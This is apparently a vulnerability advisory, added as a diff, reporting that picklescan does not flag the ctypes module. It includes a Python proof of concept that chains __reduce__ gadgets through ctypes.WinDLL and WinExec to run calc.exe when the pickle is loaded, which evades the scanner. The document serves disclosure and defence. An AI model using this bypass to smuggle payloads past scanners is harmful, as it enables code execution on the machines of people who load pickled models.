@@ -1,0 +1,55 @@
+Picklescan does not block ctypes
+
+### Summary
+Picklescan doesnt flag ctypes module as a dangerous module, which is a huge issue. ctypes is basically a foreign function interface library and can be used to
+* Load DLLs
+* Call C functions directly
+* Manipulate memory raw pointers.
+
+This can allow attackers to achieve RCE by invoking direct syscalls without going through blocked modules. Another major issue that ctypes being allowed presents is that it can be used down the line to dismantle interpreter based python sandboxes as ctypes allow direct access to raw memory.
+
+This is a more severe loophole than normal gadget chains and bypasses as raw memory access can be used for a lot of nefarious purposes down the line if left undetected
+
+### PoC
+```python
+import pickle
+import ctypes
+import operator
+
+class Kernel32Loader:
+    def __reduce__(self):
+        #we go direct to the kerneeellllllll
+        return (ctypes.WinDLL, ("kernel32.dll",))
+
+class WinExecGetter:
+    def __reduce__(self):
+        return (operator.itemgetter("WinExec"), (Kernel32Loader(),))
+
+class PopCalc:
+    def __reduce__(self):
+        #methodcaller to invoke "__call__" on the function pointer.
+        return (
+            operator.methodcaller("__call__", b"calc.exe", 1), 
+            (WinExecGetter(),)
+        )
+
+try:
+    payload = pickle.dumps(PopCalc())
+    
+    with open("calc_exploit.pkl", "wb") as f:
+        f.write(payload)
+        
+    print("Generated 'calc_exploit.pkl'")
+
+except Exception as e:
+    print(f"Generation failed: {e}")
+```
+This will create a pickle file which is not detected by the latest version of picklescan as malicious
+
+```python
+import pickle
+print("Loading bypass.pkl...")
+pickle.load(open("calc_exploit.pkl", "rb"))
+```
+
+<img width="1333" height="677" alt="image" src="https://github.com/user-attachments/assets/f5b066f3-116a-4377-a538-f293f3a6c176" />
